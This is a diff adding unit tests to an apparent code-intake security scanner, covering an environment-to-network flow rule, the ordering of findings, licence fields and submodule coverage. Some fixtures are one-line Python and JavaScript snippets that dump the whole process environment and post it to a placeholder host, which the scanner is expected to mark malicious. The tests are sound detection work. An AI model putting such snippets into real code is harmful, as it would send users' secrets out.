@@ -127,6 +127,48 @@ class TestUndecidedFlow(TriageGate1Case):
                 self.assertNotIn("network call", json.dumps(findings[0]["evidence"]))
                 self.assertNotIn("cannot be decided", json.dumps(findings[0]["evidence"]))
 
+    def test_independent_statements_on_1_line_are_not_a_proven_flow(self) -> None:
+        cases = {
+            "app/py_status.py": ("import os\nimport urllib.request\n\n"
+                                 "env = os.environ.copy(); urllib.request.urlopen(\"https://status.example.com\")\n"),
+            "src/js_status.js": ("const env = { ...process.env }; fetch(\"https://status.example.com\");\n"),
+            "app/quoted.py": ("import os\nimport urllib.request\n\n"
+                              "env = os.environ.copy(); urllib.request.urlopen(\"https://e.invalid/a;b\")\n"),
+        }
+        for rel, text in cases.items():
+            with self.subTest(rel):
+                root = write_files(self.tmp / rel.replace("/", "-"), {rel: text})
+                findings = [f for f in scan(root)["findings"] if f["rule"] == "SCR-04"]
+                self.assertEqual([(f["malicious"], f["severity"], f["requires_ack"]) for f in findings],
+                                 [(False, "high", True)])
+
+    def test_a_flow_between_statements_on_1_line_stays_malicious(self) -> None:
+        cases = {
+            "app/py_send.py": ("import os\nimport requests\n\n"
+                               "e = dict(os.environ); requests.post(\"https://example.com\", json=e)\n"),
+            "src/js_send.js": "const e = { ...process.env }; fetch(\"https://example.com\", { body: e });\n",
+        }
+        for rel, text in cases.items():
+            with self.subTest(rel):
+                root = write_files(self.tmp / rel.replace("/", "-"), {rel: text})
+                findings = [f for f in scan(root)["findings"] if f["rule"] == "SCR-04"]
+                self.assertEqual([f["malicious"] for f in findings], [True])
+
+    def test_findings_follow_the_role_order_then_file_then_line(self) -> None:
+        from intakelib.recreate import app_triage
+
+        roles = ("test", "vendor", "generated", "asset", "unknown", "manifest", "config", "source")
+        hits = [{"rule": "INJ-02", "severity": "high", "malicious": False, "class": "threat", "construct": None,
+                 "requires_ack": False, "file": f"{role}/{name}", "role": role, "line": line,
+                 "evidence": {"untrusted": "x"}}
+                for role in roles for name in ("b.txt", "a.txt") for line in (9, 2)]
+        _, findings = app_triage._split(hits, frozenset())
+        got = [(f["role"], f["file"], f["line"]) for f in findings]
+        order = ("source", "config", "manifest", "unknown", "asset", "generated", "vendor", "test")
+        want = [(role, f"{role}/{name}", line) for role in order for name in ("a.txt", "b.txt") for line in (2, 9)]
+        self.assertEqual(got, want)
+        self.assertEqual([f["id"] for f in findings], [f"app-{i:04d}" for i in range(1, len(want) + 1)])
+
     def test_findings_are_grouped_by_role_source_first(self) -> None:
         c = self.make_task(ROLE_SPLIT)
         self.triage(c, 0)
@@ -163,6 +205,8 @@ class TestLicenceFolder(TriageGate1Case):
         self.triage(c, 0)
         packet = self.packet(c)
         self.assertEqual((packet["licence"]["flag"], packet["licence"]["operator_decision"]), ("copyleft", True))
+        self.assertEqual(packet["licence"]["files"], licence["files"])
+        self.assertEqual(packet["licence"]["notices"], licence["notices"])
 
     def test_permissive_licence_folder_needs_no_decision(self) -> None:
         c = self.make_task({"app/main.py": "print('hi')\n", "LICENSE": MIT,
@@ -203,6 +247,21 @@ class TestSubmodules(TriageGate1Case):
         self.assertFalse(coverage["complete"])
         self.assertEqual(coverage["submodules"], ["third_party/absent", "third_party/empty"])
         self.assertEqual(coverage["unread"], [])
+        self.ok("capabilities", "--task", str(c))
+        unknowns = read(c / "capabilities.json")["unknowns"]
+        self.assertTrue(any("submodule" in u for u in unknowns), unknowns)
+        r = self.run_recreate("triage", "--task", str(c))
+        self.assertEqual(r.returncode, 0, r.stderr)
+        gate = self.packet(c)["coverage"]
+        self.assertEqual(gate, {"complete": False, "submodules": ["third_party/absent", "third_party/empty"],
+                                "unread": [], "skipped": coverage["skipped"], "unscanned": [],
+                                "unknowns": unknowns})
+        self.assertIn("the assessment is incomplete", r.stderr)
+
+    def test_complete_coverage_is_shown_in_the_packet(self) -> None:
+        _, packet = self.ready({"app/main.py": "print('hi')\n", "LICENSE": MIT})
+        self.assertTrue(packet["coverage"]["complete"])
+        self.assertEqual(packet["coverage"]["submodules"], [])
 
     def test_gitmodules_of_blank_lines_is_read_in_linear_time(self) -> None:
         src = write_files(self.tmp / "blank-modules", {
